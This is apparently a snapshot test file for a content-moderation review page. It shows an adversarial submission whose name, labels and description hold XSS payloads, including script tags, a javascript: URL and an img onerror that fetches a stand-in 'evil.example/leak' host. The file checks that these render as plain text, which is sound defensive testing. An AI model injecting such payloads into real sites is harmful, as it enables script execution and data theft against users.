@@ -1,0 +1,57 @@
+---
+source: lab adversarial shows a steward a smuggled spectrum for review as text
+expression: String
+---
+- link "← Back to queue" → /moderate?page=1&queue_status=pending
+- header:
+  - text "Spectrum"
+  - text "pending · revision 1"
+  - heading "<script>alert('xss-spectrum')</script> True Shooting (88002-0)" [level=1]
+  - text "<script>0</script> ↔ javascript:alert(1)"
+  - text "10 of 11 · All submissions · pending"
+  - link "Previous" → /moderate/ShoutOut/:id?page=1&queue_status=pending
+  - link "Next" → /moderate/Spectrum/:id?page=1&queue_status=pending
+- group:
+  - summary "Keyboard shortcuts"
+  - text "A approve · R focus reason to reject · J next submission · K previous submission · ? toggle shortcuts. Shortcuts pause while you type in a field."
+- heading "Spectrum submission" [level=2]
+- form:
+  - button "Approve and go to next submission"
+- text "<img src=x onerror=\"fetch('//evil.example/leak')\"> Measures perimeter poise."
+- text "Spectrum name"
+- text "<script>alert('xss-spectrum')</script> True Shooting (88002-0)"
+- text "Scale"
+- text "<script>0</script> ↔ javascript:alert(1)"
+- text "Submitted by Adversarial Probe (@pickandroll_2_adv) · less than a minute ago"
+- heading "Your decision" [level=2]
+- form:
+  - textbox "Reason or note" [multiline]
+  - text "A reason is required when rejecting or hiding content."
+  - button "Approve"
+  - button "Reject"
+- group:
+  - summary "Edit and approve"
+  - form:
+    - textbox "Name" = "<script>alert('xss-spectrum')</script> True Shooting (88002-0)"
+    - textbox "Description" [multiline]
+    - textbox "Low label" = "<script>0</script>"
+    - textbox "High label" = "javascript:alert(1)"
+    - textbox "Edit note (optional)" [multiline]
+    - button "Save edits and approve"
+- group:
+  - summary "Escalate to admin"
+  - text "Capture this case for an admin. It leaves the normal queue until the escalation is resolved. Your reason stays private to reviewers who can view the case."
+  - form:
+    - textbox "Escalation reason" [multiline] [required]
+    - button "Escalate to admin"
+- heading "AI comparison" [level=2]
+- text "Jev and Luna offer recommendations. Your decision controls publication."
+- list "AI provider configuration":
+  - text "Jev · Key missing"
+  - text "OpenAI Luna · Key missing"
+- text "Configured keys do not confirm provider availability. Each comparison records its result or failure."
+- form:
+  - button "Compare with AI"
+- heading "Decision history" [level=2]
+- list:
+  - text "Submit (new → pending) · 2026-12-06 15:00"
